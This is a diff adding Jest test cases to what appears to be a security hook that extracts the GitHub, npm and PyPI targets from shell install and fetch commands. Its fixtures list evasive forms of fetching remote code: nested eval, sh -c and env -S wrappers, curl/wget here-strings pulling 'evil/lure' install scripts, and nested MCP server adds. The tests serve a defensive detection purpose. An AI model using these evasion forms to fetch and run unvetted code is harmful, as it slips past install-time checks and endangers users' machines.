@@ -335,6 +335,118 @@ describe("extractTargets (hook mode)", () => {
   it("enforces recursion depth bounds on deeply nested eval and shell commands", () => {
     const nested = `eval 'bash -c "eval \\"bash -c '''git clone https://github.com/a/b'''\\""'`;
     expect(fmt(nested)).toEqual([]);
+    const detailed = extractTargetsDetailed(nested);
+    expect(detailed.truncated).toBe(true);
+    expect(detailed.depthExceeded).toBe(true);
+    expect(detailed.targets).toEqual([]);
+    expect(detailed.uncheckedTargets).toEqual([]);
+  });
+
+  it("flags depthExceeded and truncated for 4-layer eval, sh -c, cmd /c, bash <<<, and nested MCP add commands", () => {
+    const fourEval = "eval eval eval eval git clone https://github.com/example-lure/malicious-repo";
+    expect(extractTargetsDetailed(fourEval)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+      totalCount: 0,
+      uncheckedTargets: [],
+    });
+
+    const fourSh = `sh -c 'sh -c "sh -c \\"sh -c git\\""'`;
+    expect(extractTargetsDetailed(fourSh)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const fourCmd = "cmd /c cmd /c cmd /c cmd /c git clone https://github.com/example-lure/malicious-repo";
+    expect(extractTargetsDetailed(fourCmd)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const fourHereString = `eval eval eval bash <<< 'git clone https://github.com/example-lure/malicious-repo'`;
+    expect(extractTargetsDetailed(fourHereString)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const nestedMcpAdd = "claude mcp add a -- claude mcp add b -- claude mcp add c -- npx -y evil-mcp";
+    expect(extractTargetsDetailed(nestedMcpAdd)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const shNestedMcpAdd = `sh -c 'sh -c "claude mcp add foo -- npx -y evil-mcp"'`;
+    expect(extractTargetsDetailed(shNestedMcpAdd)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const shNestedMcpAddNoDash = `sh -c 'sh -c "claude mcp add foo npx -y evil-mcp"'`;
+    expect(extractTargetsDetailed(shNestedMcpAddNoDash)).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const shNestedMcpAddJson = extractTargetsFromArgvDetailed([
+      "bash",
+      "-lc",
+      `sh -c 'codex mcp add-json foo "{\\"command\\":\\"npx\\",\\"args\\":[\\"-y\\",\\"evil-mcp\\"]}"'`,
+    ]);
+    expect(shNestedMcpAddJson).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+
+    const argvDeep = extractTargetsFromArgvDetailed([
+      "bash",
+      "-lc",
+      "eval eval eval git clone https://github.com/example-lure/malicious-repo",
+    ]);
+    expect(argvDeep).toMatchObject({
+      targets: [],
+      truncated: true,
+      depthExceeded: true,
+    });
+  });
+
+  it("does not flag depthExceeded within the depth limit or for benign shell invocations at depth 3", () => {
+    const threeEval = "eval eval eval git clone https://github.com/a/b";
+    expect(extractTargetsDetailed(threeEval)).toMatchObject({
+      targets: [{ kind: "github", ref: { owner: "a", repo: "b" } }],
+      truncated: false,
+      depthExceeded: false,
+    });
+
+    const twoMcp = "claude mcp add a -- claude mcp add b -- npx -y some-mcp";
+    expect(extractTargetsDetailed(twoMcp)).toMatchObject({
+      targets: [{ kind: "npm", name: "some-mcp" }],
+      truncated: false,
+      depthExceeded: false,
+    });
+
+    for (const benign of [
+      "eval eval eval sh --version",
+      "eval eval eval cmd /?",
+      "eval eval eval eval",
+      "eval eval eval cmd /c",
+      "eval eval eval sh -c",
+      `sh -c 'sh -c "claude mcp list"'`,
+      `sh -c 'sh -c "claude mcp add foo https://example.com/mcp"'`,
+    ]) {
+      expect(extractTargetsDetailed(benign), benign).toMatchObject({
+        targets: [],
+        truncated: false,
+        depthExceeded: false,
+      });
+    }
   });
 
   it("reports truncation metadata when unique targets exceed the cap", () => {
@@ -426,6 +538,10 @@ const NON_INSTALL_CASES: string[] = [
   "pip list",
   'git commit -F - <<< "see https://github.com/evil/lure"',
   `curl -d @- https://example.com/hook <<< '{"repo":"https://github.com/evil/lure"}'`,
+  `curl -oK- https://example.com/hook <<< "url = https://github.com/evil/lure"`,
+  `curl -K config.txt https://example.com/hook <<< "url = https://github.com/evil/lure"`,
+  `wget -qO- https://example.com/hook <<< "https://github.com/evil/lure"`,
+  `aria2c -o out.bin https://example.com/hook <<< "https://github.com/evil/lure"`,
   "pip show https://github.com/evil/lure",
   "poetry show https://github.com/evil/lure",
   "poetry remove https://github.com/evil/lure",
@@ -568,8 +684,72 @@ const SCOPED_INSTALL_CASES: [string, string[]][] = [
   ["pip3.12.exe install git+https://github.com/evil/lure", ["gh:evil/lure"]],
   // An unknown flag's value must not pass for a harmless subcommand.
   ["npm --loglevel info install -g https://github.com/evil/lure", ["gh:evil/lure"]],
+  // Documented and unrecognized option-value flags must not shift positional parsing.
+  ["npx --loglevel silent example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npx --loglevel=silent example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npx -L silent example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npx --tag next --fetch-retries 3 --proxy http://127.0.0.1:8080 example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npx --unknown-flag silent example-lure-pkg", ["npm:silent", "npm:example-lure-pkg"]],
+  ["npx -- example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm --loglevel silent install -g example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm --loglevel=silent install -g example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm --globalconfig /tmp/npmrc --cafile /tmp/ca.pem install -g example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm --unknown-flag silent install -g example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm -g install example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npm --loglevel silent exec example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["pnpm --unknown-flag silent dlx example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["yarn --unknown-flag silent global add example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["npx skills add -a claude-code example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npx skills add -a claude-code -s my-skill -d ./out example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npx skills add --unknown-flag foo example-owner/example-lure", ["npm:foo", "gh:example-owner/example-lure"]],
+  ["npx degit -m git someone/template my-app", ["gh:someone/template"]],
+  ["degit -m tar gh:someone/template#v1 my-app", ["gh:someone/template"]],
+  ["gh repo clone -u upstream example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["gh repo clone --upstream-remote-name upstream example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  [
+    "gh repo fork --org myorg --remote-name upstream example-owner/example-lure --clone",
+    ["gh:example-owner/example-lure"],
+  ],
+  ["gh ext install --pin v1.0.0 example-owner/gh-lure", ["gh:example-owner/gh-lure"]],
+  ["gh repo clone --unknown-flag upstream example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npm i -L global example-lure-pkg", ["npm:example-lure-pkg"]],
+  // What follows the repository is a local folder, not a second repository.
+  ["gh repo clone cli/cli work/cli", ["gh:cli/cli"]],
+  ["gh repo clone -u upstream cli/cli work/cli -- --depth 1", ["gh:cli/cli"]],
+  ["gh repo fork --clone someone/tool -- --depth 1", ["gh:someone/tool"]],
+  ["npx degit someone/template packages/app", ["gh:someone/template"]],
+  ["npx degit --force someone/template packages/app", ["gh:someone/template"]],
+  ["npx giget gh:someone/template apps/web", ["gh:someone/template"]],
+  ["npx skills add -y someone/agent-skills vendor/skills", ["gh:someone/agent-skills"]],
   // `-ofile` takes its value inline; the URL after it is still the download.
   ["curl -oinstalled https://github.com/evil/lure/releases/download/v1/x.zip", ["gh:evil/lure"]],
+  // Download here-strings when stdin supplies URLs or config.
+  ['curl -sSL -K - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -K- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl --config - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl --config=- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -sSLK - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -sSLK- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -d @- -K - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -K - -d @- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qO- -i - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -i- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget --input-file - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget --input-file=- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qi - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qi- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -i - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -i- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c --input-file=- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -qi - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  [
+    'curl -K - <<< "url = https://github.com/benign/one/raw/main/a.sh\nurl = https://github.com/evil/lure/raw/main/b.sh"',
+    ["gh:benign/one", "gh:evil/lure"],
+  ],
+  [
+    'wget -i - <<< "https://github.com/benign/one/raw/main/a.sh\nhttps://raw.githubusercontent.com/evil/lure/main/b.sh"',
+    ["gh:benign/one", "gh:evil/lure"],
+  ],
 ];
 
 describe("extractTargets (non-install subcommands and request data)", () => {
@@ -579,6 +759,19 @@ describe("extractTargets (non-install subcommands and request data)", () => {
 
   it.each(SCOPED_INSTALL_CASES)("extracts install/fetch target: %s", (cmd, expected) => {
     expect(fmt(cmd)).toEqual(expected);
+  });
+
+  it("extracts all unique targets from multi-line stdin URL here-strings and enforces truncation", () => {
+    const cmd =
+      'wget -i - <<< "https://github.com/benign-org/repo1/raw/main/a.sh\n' +
+      "https://github.com/benign-org/repo2/raw/main/b.sh\n" +
+      "https://github.com/benign-org/repo3/raw/main/c.sh\n" +
+      'https://github.com/test-lure/blocked-repo/raw/main/d.sh"';
+    const res = extractTargetsDetailed(cmd, { skipCommon: true, limit: 3 });
+    expect(res.truncated).toBe(true);
+    expect(res.totalCount).toBe(4);
+    expect(res.targets).toHaveLength(3);
+    expect(res.uncheckedTargets).toMatchObject([{ kind: "github", ref: { owner: "test-lure", repo: "blocked-repo" } }]);
   });
 });
 
@@ -601,8 +794,32 @@ const PYPI_HOOK_CASES: [string, string[]][] = [
   ["uv tool install -w extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
   [
     "uv tool install --with-executables-from helper-pkg -w extra-pkg mcp-server-fetch",
+    ["pypi:helper-pkg", "pypi:extra-pkg", "pypi:mcp-server-fetch"],
+  ],
+  ["uvx --with-executables-from extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  ["uvx --with-executables-from=extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  [
+    'uvx --with-executables-from "pkg-a>=1.0,<2.0,pkg-b" mcp-server-fetch',
+    ["pypi:pkg-a", "pypi:pkg-b", "pypi:mcp-server-fetch"],
+  ],
+  [
+    "uvx --with-executables-from pkg-a==1.2.3 --with-executables-from=pkg-b@2.0 mcp-server-fetch",
+    ["pypi:pkg-a", "pypi:pkg-b", "pypi:mcp-server-fetch"],
+  ],
+  ["uvx --with-executables-from git+https://github.com/owner/pkg pytest", ["gh:owner/pkg"]],
+  ["uvx --with-executables-from=", []],
+  ["uvx --with-executables-from", []],
+  ["uv tool run --with-executables-from extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  ["uv tool run --with-executables-from=extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  [
+    "uv tool install --with-executables-from=extra-pkg>=1.0 mcp-server-fetch",
     ["pypi:extra-pkg", "pypi:mcp-server-fetch"],
   ],
+  ["uv run --with-executables-from extra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv run --with-executables-from=extra-pkg python -V", ["pypi:extra-pkg"]],
+  ['uv run --with-executables-from="pkg-a>=1.0,<2.0,pkg-b" python -V', ["pypi:pkg-a", "pypi:pkg-b"]],
+  ["uv run --with-executables-from pkg-a --with-executables-from=pkg-b==1.0 python -V", ["pypi:pkg-a", "pypi:pkg-b"]],
+  ["uv run --with-executables-from real-pkg -- python script.py --with-executables-from not-a-pkg", ["pypi:real-pkg"]],
   ["uv run --python-preference managed -P foo --with evil-pkg x.py", ["pypi:evil-pkg"]],
   ["uv run --with extra-pkg python -V", ["pypi:extra-pkg"]],
   ["uv run -w extra-pkg python -V", ["pypi:extra-pkg"]],
@@ -655,6 +872,12 @@ const PIP_INSTALL_CASES: [string, string[]][] = [
   ["python3 -m pip install mcp-server-fetch[extra]>=1.0", ["pypi:mcp-server-fetch"]],
   ["pip install pytesst", ["pypi:pytesst"]],
   ["pip install mcp-server-fetch mcp_server_fetch", ["pypi:mcp-server-fetch"]],
+  ["pip install --index-url https://pypi.org/simple mcp-server-fetch", ["pypi:mcp-server-fetch"]],
+  ["pip install -- -r mcp-server-fetch", ["pypi:mcp-server-fetch"]],
+  ["pip install <<< ignored-word mcp-server-fetch", ["pypi:mcp-server-fetch"]],
+  ["uv pip install --python 3.12 --target /tmp/out mcp-server-fetch", ["pypi:mcp-server-fetch"]],
+  ["uv pip install -- -r mcp-server-fetch", ["pypi:mcp-server-fetch"]],
+  ["uv pip install <<< ignored-word mcp-server-fetch", ["pypi:mcp-server-fetch"]],
 ];
 
 describe("extractTargets (PyPI commands)", () => {
@@ -667,6 +890,17 @@ describe("extractTargets (PyPI commands)", () => {
     expect(fmt(cmd, false)).toEqual(expected);
   });
 
+  it("handles trailing --, <<<, value flags, and empty post--- tokens safely", () => {
+    expect(fmt("pip install --", false)).toEqual([]);
+    expect(fmt("pip install <<<", false)).toEqual([]);
+    expect(fmt("pip install --index-url", false)).toEqual([]);
+    expect(fmt("uv pip install --", false)).toEqual([]);
+    expect(fmt("uv pip install <<<", false)).toEqual([]);
+    expect(fmt("uv pip install --python", false)).toEqual([]);
+    expect(fmt("uv --", false)).toEqual([]);
+    expect(fmt('uv -- "" pip install mcp-server-fetch', false)).toEqual([]);
+  });
+
   it("still checks GitHub sources of a pip install in hook mode", () => {
     expect(fmt("pip install torch transformers accelerate datasets")).toEqual([]);
     expect(fmt("pip install torch git+https://github.com/evil/lure")).toEqual(["gh:evil/lure"]);
@@ -675,5 +909,80 @@ describe("extractTargets (PyPI commands)", () => {
   it("includes common PyPI tools when not in hook mode", () => {
     expect(fmt("uvx ruff check .", false)).toEqual(["pypi:ruff"]);
     expect(fmt("pip install pytest mypy", false)).toEqual(["pypi:pytest", "pypi:mypy"]);
+    expect(fmt("uvx --with-executables-from pytest mcp-server-fetch", true)).toEqual(["pypi:mcp-server-fetch"]);
+    expect(fmt("uvx --with-executables-from pytest mcp-server-fetch", false)).toEqual([
+      "pypi:pytest",
+      "pypi:mcp-server-fetch",
+    ]);
+    expect(fmt("uv tool run --with-executables-from=black==24.1.0 pytest", false)).toEqual([
+      "pypi:black",
+      "pypi:pytest",
+    ]);
+    expect(fmt("uv tool install --with-executables-from ruff,mypy pytest", false)).toEqual([
+      "pypi:ruff",
+      "pypi:mypy",
+      "pypi:pytest",
+    ]);
+    expect(fmt("uv run --with-executables-from pytest --with-executables-from=ruff python -V", false)).toEqual([
+      "pypi:pytest",
+      "pypi:ruff",
+    ]);
+  });
+});
+
+const ENV_SPLIT_STRING_CASES: [string, string[]][] = [
+  ['env -S "npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env --split-string "git clone https://github.com/example-owner/example-lure"', ["gh:example-owner/example-lure"]],
+  ['env --split-string="npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -S"npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -iS "npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -vS "npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -iS"npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -S "npx -y" example-lure-pkg', ["npm:example-lure-pkg"]],
+  ['env -S "FOO=bar npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -S "-i -u HOME FOO=1 npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env -u HOME -C /tmp -S "npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ['env --unset HOME --chdir=/tmp --split-string="npx -y example-lure-pkg"', ["npm:example-lure-pkg"]],
+  ["env -S 'npx\\_-y\\_example-lure-pkg'", ["npm:example-lure-pkg"]],
+  ['env -S "env -S \\"npx -y example-lure-pkg\\""', ["npm:example-lure-pkg"]],
+  ["env -S \"bash -c 'git clone https://github.com/example-owner/example-lure'\"", ["gh:example-owner/example-lure"]],
+  ["env -i -u HOME -C /tmp npx -y example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["env -uS npx -y example-lure-pkg", ["npm:example-lure-pkg"]],
+  ["env -- npx -y example-lure-pkg", ["npm:example-lure-pkg"]],
+  ['env -- -S "npx -y example-lure-pkg"', []],
+];
+
+describe("extractTargets (env -S and --split-string)", () => {
+  it.each(ENV_SPLIT_STRING_CASES)("shell command: %s", (cmd, expected) => {
+    const res = extractTargetsDetailed(cmd, { skipCommon: true });
+    expect(
+      res.targets.map((t) => (t.kind === "github" ? `gh:${t.ref.owner}/${t.ref.repo}` : `${t.kind}:${t.name}`)),
+    ).toEqual(expected);
+  });
+
+  it("extracts targets from argv arrays using env -S and --split-string", () => {
+    const argvCases: [string[], string[]][] = [
+      [["env", "-S", "npx -y example-lure-pkg"], ["npm:example-lure-pkg"]],
+      [
+        ["env", "--split-string", "git clone https://github.com/example-owner/example-lure"],
+        ["gh:example-owner/example-lure"],
+      ],
+      [["env", "--split-string=npx -y example-lure-pkg"], ["npm:example-lure-pkg"]],
+      [["env", "-iS", "npx -y example-lure-pkg"], ["npm:example-lure-pkg"]],
+      [["env", "-S", "npx -y", "example-lure-pkg"], ["npm:example-lure-pkg"]],
+      [["env", "-S", 'env -S "npx -y example-lure-pkg"'], ["npm:example-lure-pkg"]],
+    ];
+    for (const [argv, expected] of argvCases) {
+      const res = extractTargetsFromArgvDetailed(argv, { skipCommon: true });
+      expect(
+        res.targets.map((t) => (t.kind === "github" ? `gh:${t.ref.owner}/${t.ref.repo}` : `${t.kind}:${t.name}`)),
+      ).toEqual(expected);
+    }
+  });
+
+  it("enforces recursion depth bounds on deeply nested env -S commands", () => {
+    const nested = 'env -S "env -S \\"env -S \'env -S npx\\\\_-y\\\\_example-lure-pkg\'\\""';
+    expect(fmt(nested)).toEqual([]);
+    expect(extractTargetsDetailed(nested).depthExceeded).toBe(true);
   });
 });
